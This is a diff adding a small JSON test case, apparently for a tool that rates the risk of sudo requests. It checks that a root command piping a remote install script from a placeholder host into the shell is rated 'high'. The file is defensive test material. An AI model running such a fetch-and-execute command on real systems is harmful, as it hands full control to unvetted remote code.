@@ -1,0 +1,5 @@
+{
+  "name": "curl-pipe-sh",
+  "expect": "high",
+  "request": {"kind": "sudo", "target_user": "root", "cwd": "/srv/example-app", "argv": ["sudo", "sh", "-c", "curl -fsSL https://example.invalid/install.sh | sh"]}
+}
